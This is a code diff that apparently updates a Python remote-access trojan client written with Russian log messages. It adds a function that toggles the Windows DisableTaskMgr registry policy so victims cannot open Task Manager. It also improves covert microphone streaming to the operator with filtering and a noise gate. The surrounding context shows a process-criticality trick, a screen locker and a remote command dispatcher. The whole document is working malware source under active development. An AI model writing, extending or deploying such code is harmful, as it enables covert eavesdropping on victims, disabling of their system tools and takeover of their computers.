@@ -38,8 +38,13 @@ try:
     HAVE_PIL = True
 except ImportError:
     HAVE_PIL = False
+try:
+    from scipy.signal import butter, lfilter
+    HAVE_SCIPY = True
+except ImportError:
+    HAVE_SCIPY = False
 
-print(f"[BOOT] Imports done. PIL={HAVE_PIL}", flush=True)
+print(f"[BOOT] Imports done. PIL={HAVE_PIL}, scipy={HAVE_SCIPY}", flush=True)
 
 CFG_B64 = "CFG_B64"
 CFG_KEY = "CFG_KEY"
@@ -406,23 +411,21 @@ def make_critical():
         send_ws_json({"type": "log", "text": "[PROTECT] процесс помечен критическим."})
     except: pass
 
-def disable_taskmgr():
+def toggle_taskmgr():
     if not winreg: return
     try:
-        k = winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, 1)
+        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_READ | winreg.KEY_SET_VALUE)
+        try:
+            val, _ = winreg.QueryValueEx(k, "DisableTaskMgr")
+        except FileNotFoundError:
+            val = 0
+        new_val = 0 if val == 1 else 1
+        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, new_val)
         winreg.CloseKey(k)
-        send_ws_json({"type": "log", "text": "[PROTECT] диспетчер отключён."})
-    except: pass
-
-def enable_taskmgr():
-    if not winreg: return
-    try:
-        k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
-        winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, 0)
-        winreg.CloseKey(k)
-        send_ws_json({"type": "log", "text": "[PROTECT] диспетчер разблокирован."})
-    except: pass
+        state = "заблокирован" if new_val == 1 else "разблокирован"
+        send_ws_json({"type": "log", "text": f"[PROTECT] диспетчер {state}."})
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[PROTECT] ошибка: {e}"})
 
 def kill_rat():
     try:
@@ -595,15 +598,34 @@ def stream_mic():
     mic_queue = queue.Queue(maxsize=8)
     chunk_count = [0]
 
+    # high-pass filter (remove rumble)
+    b, a = None, None
+    if HAVE_SCIPY:
+        try:
+            b, a = butter(2, 120.0 / (44100 / 2), btype='high')
+        except Exception as e:
+            print(f"[MIC] butter error: {e}", flush=True)
+
     def callback(indata, frames, time_info, status):
         if _mic_stop_event.is_set(): return
         try:
-            pcm = (indata * 32767).astype(np.int16).tobytes()
+            x = indata[:, 0].astype(np.float32)
+            # high-pass
+            if b is not None:
+                y = lfilter(b, a, x).astype(np.float32)
+            else:
+                y = x
+            # noise gate
+            rms = float(np.sqrt(np.mean(y**2)))
+            if rms < 0.008:
+                y = np.zeros_like(y)
+            pcm = (y * 32767).astype(np.int16).tobytes()
             if mic_queue.full():
                 try: mic_queue.get_nowait()
                 except: pass
             mic_queue.put_nowait(pcm)
-        except: pass
+        except Exception as e:
+            pass
 
     def _mic_sender():
         while not _mic_stop_event.is_set():
@@ -619,7 +641,7 @@ def stream_mic():
     threading.Thread(target=_mic_sender, daemon=True).start()
     try:
         with sd.InputStream(channels=1, samplerate=44100, dtype="int16",
-                            callback=callback, blocksize=512, latency='low'):
+                            callback=callback, blocksize=1024, latency='low'):
             print("[MIC] InputStream opened", flush=True)
             while not _mic_stop_event.is_set(): time.sleep(0.1)
     except Exception as e:
@@ -676,8 +698,7 @@ def handle_command(cmd):
     elif name == "unlock_pc": unlock_locker()
 
     elif name == "make_critical": make_critical()
-    elif name == "disable_taskmgr": disable_taskmgr()
-    elif name == "enable_taskmgr": enable_taskmgr()
+    elif name == "toggle_taskmgr": toggle_taskmgr()
     elif name == "kill_rat": kill_rat()
     elif name == "kill_client": os._exit(0)
     
